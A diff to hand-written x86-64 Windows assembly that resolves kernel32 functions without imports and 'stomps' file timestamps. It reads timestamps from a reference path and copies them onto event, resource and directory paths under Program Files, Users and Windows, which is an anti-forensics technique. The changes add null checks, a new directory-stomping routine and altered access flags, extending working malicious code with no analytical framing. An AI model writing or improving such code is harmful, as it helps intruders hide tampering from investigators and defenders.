@@ -52,27 +52,31 @@ search_kernel32:
     call lookup_api
     mov [rbp - 32], rax
 
+    mov rax, [rbp - 8]
+    test rax, rax
+    jz done
+    mov rax, [rbp - 16]
+    test rax, rax
+    jz done
+    mov rax, [rbp - 24]
+    test rax, rax
+    jz done
+    mov rax, [rbp - 32]
+    test rax, rax
+    jz done
+
 read_reference:
-    mov rax, 0x72676f72505c3a43
+    mov rax, 0x73726573555c3a43
     mov [rbp - 256], rax
-    mov rax, 0x73656c6946206d61
-    mov [rbp - 248], rax
-    mov rax, 0x6f736f7263694d5c
-    mov [rbp - 240], rax
-    mov rax, 0x53204c5153207466
-    mov [rbp - 232], rax
-    mov eax, 0x65767265
-    mov [rbp - 224], eax
-    mov byte ptr [rbp - 220], 0x72
-    mov byte ptr [rbp - 219], 0
+    mov byte ptr [rbp - 248], 0
 
     lea rcx, [rbp - 256]
-    mov edx, 0x80
-    mov r8d, 3
+    mov edx, 0x80000000
+    mov r8d, 7
     xor r9, r9
     sub rsp, 64
     mov qword ptr [rsp + 32], 3
-    mov eax, 0x02000000
+    mov eax, 0x02000080
     mov qword ptr [rsp + 40], rax
     mov qword ptr [rsp + 48], 0
     call [rbp - 8]
@@ -81,19 +85,29 @@ read_reference:
     cmp rax, -1
     je done
 
+    mov [rbp - 344], rax
     mov rcx, rax
-    mov [rbp - 72], rax
-    lea rdx, [rbp - 48]
-    lea r8, [rbp - 56]
-    lea r9, [rbp - 64]
+    lea rdx, [rbp - 320]
+    lea r8, [rbp - 328]
+    lea r9, [rbp - 336]
     sub rsp, 32
     call [rbp - 16]
     add rsp, 32
+    test eax, eax
+    jz ref_close_bad
 
-    mov rcx, [rbp - 72]
+    mov rcx, [rbp - 344]
     sub rsp, 32
     call [rbp - 32]
     add rsp, 32
+    jmp stomp_events_dir
+
+ref_close_bad:
+    mov rcx, [rbp - 344]
+    sub rsp, 32
+    call [rbp - 32]
+    add rsp, 32
+    jmp done
 
 stomp_events_dir:
     mov rax, 0x72676f72505c3a43
@@ -104,7 +118,7 @@ stomp_events_dir:
     mov [rbp - 240], eax
     mov byte ptr [rbp - 236], 0x73
     mov byte ptr [rbp - 235], 0
-    call stomp_file
+    call stomp_dir
 
 stomp_resources_writer:
     mov rax, 0x6f646e69575c3a43
@@ -187,32 +201,47 @@ done:
 stomp_file:
     lea rcx, [rbp - 256]
     mov edx, 0x100
-    mov r8d, 3
+    mov r8d, 7
     xor r9, r9
-    sub rsp, 64
+    sub rsp, 56
     mov qword ptr [rsp + 32], 3
-    mov eax, 0x02000000
+    mov eax, 0x80
     mov qword ptr [rsp + 40], rax
     mov qword ptr [rsp + 48], 0
     call [rbp - 8]
-    add rsp, 64
+    add rsp, 56
+    jmp stomp_after_open
 
+stomp_dir:
+    lea rcx, [rbp - 256]
+    mov edx, 0xC0000000
+    mov r8d, 7
+    xor r9, r9
+    sub rsp, 56
+    mov qword ptr [rsp + 32], 3
+    mov eax, 0x02000080
+    mov qword ptr [rsp + 40], rax
+    mov qword ptr [rsp + 48], 0
+    call [rbp - 8]
+    add rsp, 56
+
+stomp_after_open:
     cmp rax, -1
     je stomp_skip
 
-    mov [rbp - 72], rax
+    mov [rbp - 344], rax
     mov rcx, rax
-    lea rdx, [rbp - 48]
-    lea r8, [rbp - 56]
-    lea r9, [rbp - 64]
-    sub rsp, 32
+    xor edx, edx
+    xor r8, r8
+    lea r9, [rbp - 336]
+    sub rsp, 40
     call [rbp - 24]
-    add rsp, 32
+    add rsp, 40
 
-    mov rcx, [rbp - 72]
-    sub rsp, 32
+    mov rcx, [rbp - 344]
+    sub rsp, 40
     call [rbp - 32]
-    add rsp, 32
+    add rsp, 40
 
 stomp_skip:
     ret
